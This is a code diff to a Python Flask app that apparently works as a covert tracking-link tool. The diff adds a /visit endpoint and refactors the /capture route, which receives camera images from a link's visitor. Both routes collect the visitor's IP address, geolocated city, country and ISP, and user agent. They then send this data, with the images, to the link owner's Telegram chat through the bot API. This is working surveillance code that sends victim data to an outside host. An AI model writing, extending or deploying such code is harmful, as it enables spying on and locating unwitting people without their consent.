@@ -8,7 +8,6 @@ from flask import Flask, request, jsonify, send_from_directory, render_template,
 
 app = Flask(__name__)
 
-# Token MUST come from environment — no default, crash if missing
 BOT_TOKEN = os.environ["BOT_TOKEN"]
 BASE_URL = os.environ.get("BASE_URL", "http://localhost:5000")
 
@@ -30,6 +29,20 @@ def load_map():
 def save_map(m):
     json.dump(m, open(MAP_FILE, "w"))
 
+def get_client_info():
+    ip = request.headers.get('X-Forwarded-For', request.remote_addr)
+    if ip and ',' in ip:
+        ip = ip.split(',')[0].strip()
+    try:
+        ip_info = requests.get(f"http://ip-api.com/json/{ip}", timeout=5).json()
+        city = ip_info.get('city', 'Unknown')
+        country = ip_info.get('country', 'Unknown')
+        isp = ip_info.get('isp', 'Unknown')
+    except Exception:
+        city, country, isp = "Unknown", "Unknown", "Unknown"
+    ua = request.headers.get("User-Agent", "")[:100]
+    return ip, city, country, isp, ua
+
 @app.route("/")
 def index():
     return render_template("index.html")
@@ -40,12 +53,43 @@ def serve_img(token):
     response.headers['Cache-Control'] = 'no-store, no-cache, must-revalidate, max-age=0'
     return response
 
+@app.route("/visit", methods=["POST"])
+def visit():
+    data = request.get_json() or {}
+    token = data.get("token")
+    m = load_map()
+    chat_id = m.get(token)
+    if not chat_id:
+        return jsonify({"ok": False, "err": "bad token"}), 400
+
+    ip, city, country, isp, ua = get_client_info()
+
+    text = (
+        f"👀 **Link Opened (No Camera)**\n"
+        f"🔢 IP: `{ip}`\n"
+        f"📍 {city}, {country}\n"
+        f"📡 {isp}\n"
+        f"🖥️ {ua}\n"
+        f"🔗 Token: `{token}`"
+    )
+
+    try:
+        requests.post(
+            f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
+            data={"chat_id": chat_id, "text": text, "parse_mode": "Markdown"},
+            timeout=15,
+        )
+    except Exception as e:
+        print("visit msg error:", e)
+
+    return jsonify({"ok": True})
+
 @app.route("/capture", methods=["POST"])
 def capture():
     data = request.get_json()
     token = data.get("token")
     image_b64 = data.get("image")
-    
+
     m = load_map()
     chat_id = m.get(token)
     if not chat_id:
@@ -57,20 +101,8 @@ def capture():
     with open(os.path.join(RECV_DIR, fname), "wb") as f:
         f.write(img_bytes)
 
-    ip = request.headers.get('X-Forwarded-For', request.remote_addr)
-    if ip and ',' in ip:
-        ip = ip.split(',')[0].strip()
-    
-    try:
-        ip_info = requests.get(f"http://ip-api.com/json/{ip}", timeout=5).json()
-        city = ip_info.get('city', 'Unknown')
-        country = ip_info.get('country', 'Unknown')
-        isp = ip_info.get('isp', 'Unknown')
-    except:
-        city, country, isp = "Unknown", "Unknown", "Unknown"
+    ip, city, country, isp, ua = get_client_info()
 
-    ua = request.headers.get("User-Agent", "")[:100]
-    
     caption_text = (
         f"📸 **New Capture**\n"
         f"🔢 IP: `{ip}`\n"
@@ -96,7 +128,6 @@ def capture():
 
     return jsonify({"ok": True})
 
-# start bot thread
 from bot import run_bot
 
 _bot_thread = threading.Thread(target=run_bot, daemon=True)
